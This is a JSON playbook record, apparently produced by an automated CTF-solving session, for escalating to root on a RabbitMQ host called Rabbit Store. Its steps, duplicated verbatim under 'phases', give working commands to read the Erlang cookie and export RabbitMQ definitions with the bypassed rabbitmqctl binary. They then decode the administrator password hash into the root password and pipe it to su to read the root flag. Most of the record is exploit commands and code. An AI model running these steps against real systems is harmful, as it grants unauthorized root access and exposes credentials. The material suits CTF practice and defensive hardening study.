@@ -1,0 +1,403 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "linux-rabbitmq-erlang-cookie-root-hash-privesc",
+  "technique_id": "TECH-0A0A19BD747AD5C3",
+  "name": "RabbitMQ Erlang Cookie to Root Password Hash",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "rabbitmq_privesc",
+  "platform": "Linux / RabbitMQ CTF",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "RabbitMQ",
+    "Erlang cookie",
+    "SHA-256",
+    "Linux su"
+  ],
+  "description": "A world-readable /var/lib/rabbitmq/.erlang.cookie lets a low-privilege shell authenticate to the local RabbitMQ node. Use the real CLI with the cookie to export definitions; the administrator user's rabbit_password_hashing_sha256 hash is base64(salt[4] || SHA-256(salt||password)). When the challenge hints that the OS root password is the SHA-256 digest, decode the hash, drop the 4-byte salt, hex-encode the remaining 32 bytes, and su to root.",
+  "concept": "Escalate from a low-privilege shell to root through a readable RabbitMQ Erlang cookie and exposed password hash.",
+  "objective": "Escalate from a low-privilege shell to root through a readable RabbitMQ Erlang cookie and exposed password hash.",
+  "prerequisites": [],
+  "indicators": [
+    "ports 4369/25672 (EPMD/RabbitMQ)",
+    "world-readable /var/lib/rabbitmq/.erlang.cookie",
+    "/usr/sbin/rabbitmqctl wrapper refuses non-root/rabbitmq users",
+    "exported definitions contain a rabbit_password_hashing_sha256 hash"
+  ],
+  "flag_method": {
+    "method": "The derived OS root password gives a root shell; read /root/root.txt.",
+    "location": "/root/root.txt",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "The /usr/sbin/rabbitmqctl wrapper only runs as root/rabbitmq; call /usr/lib/rabbitmq/bin/rabbitmqctl directly from a low-priv shell.",
+    "RABBITMQ_ERLANG_COOKIE still works in RabbitMQ 3.9 despite the deprecation warning.",
+    "RabbitMQ SHA-256 password hashes are base64(salt[4] || digest); the salt is the first 8 hex chars.",
+    "Do not crack the SHA-256 when the challenge hint says the digest itself is the OS password.",
+    "A plain printf pipe to su worked; script -qec introduced a pty and caused authentication failure."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on Rabbit Store: read the cookie, exported definitions with the real rabbitmqctl binary, derived the root password from the administrator hash, and read /root/root.txt as root.",
+    "evidence": "export_definitions contained the root password_hash; base64-decode/drop-salt produced the OS password; su - root returned uid=0 and the root flag.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T15:54:41.174084+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on Rabbit Store: read the cookie, exported definitions with the real rabbitmqctl binary, derived the root password from the administrator hash, and read /root/root.txt as root. export_definitions contained the root password_hash; base64-decode/drop-salt produced the OS password; su - root returned uid=0 and the root flag.",
+  "when": {
+    "signals": [
+      "RabbitMQ node reachable locally",
+      "Erlang cookie readable",
+      "administrator password_hash in definitions",
+      "need root password or root.txt"
+    ],
+    "services": [
+      "epmd",
+      "rabbitmq"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "read-cookie",
+      "order": 1,
+      "phase": "exploitation",
+      "title": "Read the Erlang cookie",
+      "action": "From the low-privilege shell, read the RabbitMQ cookie file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat /var/lib/rabbitmq/.erlang.cookie",
+      "commands": [
+        {
+          "shell": "cat /var/lib/rabbitmq/.erlang.cookie",
+          "description": "",
+          "expected": "A short cookie string used for Erlang distribution authentication."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A short cookie string used for Erlang distribution authentication.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Look for /var/lib/rabbitmq/.erlang.cookie or the rabbitmq user's home.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "export-definitions",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Query RabbitMQ with the real CLI",
+      "action": "Invoke the underlying rabbitmqctl binary (the /usr/sbin wrapper refuses non-root/rabbitmq users) with the cookie in RABBITMQ_ERLANG_COOKIE and the node name.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "RABBITMQ_ERLANG_COOKIE=\"<cookie>\" /usr/lib/rabbitmq/bin/rabbitmqctl -n rabbit@<host> export_definitions /tmp/conf.json",
+      "commands": [
+        {
+          "shell": "RABBITMQ_ERLANG_COOKIE=\"<cookie>\" /usr/lib/rabbitmq/bin/rabbitmqctl -n rabbit@<host> export_definitions /tmp/conf.json",
+          "description": "",
+          "expected": "A definitions JSON file is written; list_users may also show the administrator account and a hint."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A definitions JSON file is written; list_users may also show the administrator account and a hint.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --erlang-cookie if supported, or run as rabbitmq/root; check the node name with epmd/ps.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "extract-hash",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Extract the administrator password hash",
+      "action": "Read the JSON users array and locate the administrator/root entry's password_hash. The format is base64(salt[4] || SHA-256(salt||password)).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c 'import json;d=json.load(open(\"/tmp/conf.json\"));print([u for u in d[\"users\"] if \"administrator\" in u.get(\"tags\",[])])'",
+      "commands": [
+        {
+          "shell": "python3 -c 'import json;d=json.load(open(\"/tmp/conf.json\"));print([u for u in d[\"users\"] if \"administrator\" in u.get(\"tags\",[])])'",
+          "description": "",
+          "expected": "A base64 password_hash for the root/administrator user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A base64 password_hash for the root/administrator user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect all users; the hint may be stored in another user's name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "derive-root-pw",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Derive the OS root password",
+      "action": "Base64-decode the hash, drop the first 4 bytes (salt), and hex-encode the remaining 32 bytes. If the hint says the OS root password is the SHA-256 digest, that hex string is the password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\nh=base64.b64decode(password_hash).hex()\nsalt=h[:8]; rootpw=h[8:]\nprint(salt, rootpw)",
+      "language": "python",
+      "tool": "",
+      "expected": "A 64-hex-character root password.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the hint instead says use the digest as a RabbitMQ password, use it there; do not waste time cracking SHA-256.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "su-root",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Switch to root and read the flag",
+      "action": "Feed the derived password to su over stdin and run the root command. A plain pipe works in this environment; a script/pty wrapper can garble the password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "printf '<rootpw>\\n' | su - root -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "printf '<rootpw>\\n' | su - root -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "uid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use expect or a Python pty if su insists on a tty; verify the password has no trailing whitespace.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "read-cookie",
+      "order": 1,
+      "phase": "exploitation",
+      "title": "Read the Erlang cookie",
+      "action": "From the low-privilege shell, read the RabbitMQ cookie file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cat /var/lib/rabbitmq/.erlang.cookie",
+      "commands": [
+        {
+          "shell": "cat /var/lib/rabbitmq/.erlang.cookie",
+          "description": "",
+          "expected": "A short cookie string used for Erlang distribution authentication."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A short cookie string used for Erlang distribution authentication.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Look for /var/lib/rabbitmq/.erlang.cookie or the rabbitmq user's home.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "export-definitions",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Query RabbitMQ with the real CLI",
+      "action": "Invoke the underlying rabbitmqctl binary (the /usr/sbin wrapper refuses non-root/rabbitmq users) with the cookie in RABBITMQ_ERLANG_COOKIE and the node name.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "RABBITMQ_ERLANG_COOKIE=\"<cookie>\" /usr/lib/rabbitmq/bin/rabbitmqctl -n rabbit@<host> export_definitions /tmp/conf.json",
+      "commands": [
+        {
+          "shell": "RABBITMQ_ERLANG_COOKIE=\"<cookie>\" /usr/lib/rabbitmq/bin/rabbitmqctl -n rabbit@<host> export_definitions /tmp/conf.json",
+          "description": "",
+          "expected": "A definitions JSON file is written; list_users may also show the administrator account and a hint."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A definitions JSON file is written; list_users may also show the administrator account and a hint.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --erlang-cookie if supported, or run as rabbitmq/root; check the node name with epmd/ps.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "extract-hash",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Extract the administrator password hash",
+      "action": "Read the JSON users array and locate the administrator/root entry's password_hash. The format is base64(salt[4] || SHA-256(salt||password)).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "python3 -c 'import json;d=json.load(open(\"/tmp/conf.json\"));print([u for u in d[\"users\"] if \"administrator\" in u.get(\"tags\",[])])'",
+      "commands": [
+        {
+          "shell": "python3 -c 'import json;d=json.load(open(\"/tmp/conf.json\"));print([u for u in d[\"users\"] if \"administrator\" in u.get(\"tags\",[])])'",
+          "description": "",
+          "expected": "A base64 password_hash for the root/administrator user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A base64 password_hash for the root/administrator user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Inspect all users; the hint may be stored in another user's name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "derive-root-pw",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Derive the OS root password",
+      "action": "Base64-decode the hash, drop the first 4 bytes (salt), and hex-encode the remaining 32 bytes. If the hint says the OS root password is the SHA-256 digest, that hex string is the password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\nh=base64.b64decode(password_hash).hex()\nsalt=h[:8]; rootpw=h[8:]\nprint(salt, rootpw)",
+      "language": "python",
+      "tool": "",
+      "expected": "A 64-hex-character root password.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the hint instead says use the digest as a RabbitMQ password, use it there; do not waste time cracking SHA-256.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "su-root",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Switch to root and read the flag",
+      "action": "Feed the derived password to su over stdin and run the root command. A plain pipe works in this environment; a script/pty wrapper can garble the password.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "printf '<rootpw>\\n' | su - root -c 'id; cat /root/root.txt'",
+      "commands": [
+        {
+          "shell": "printf '<rootpw>\\n' | su - root -c 'id; cat /root/root.txt'",
+          "description": "",
+          "expected": "uid=0(root) and the root flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "uid=0(root) and the root flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use expect or a Python pty if su insists on a tty; verify the password has no trailing whitespace.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "rabbitmqctl",
+    "base64",
+    "python3",
+    "su"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T15:54:41.174457+00:00",
+  "updated_at": "2026-12-02T15:54:41.196083+00:00"
+}
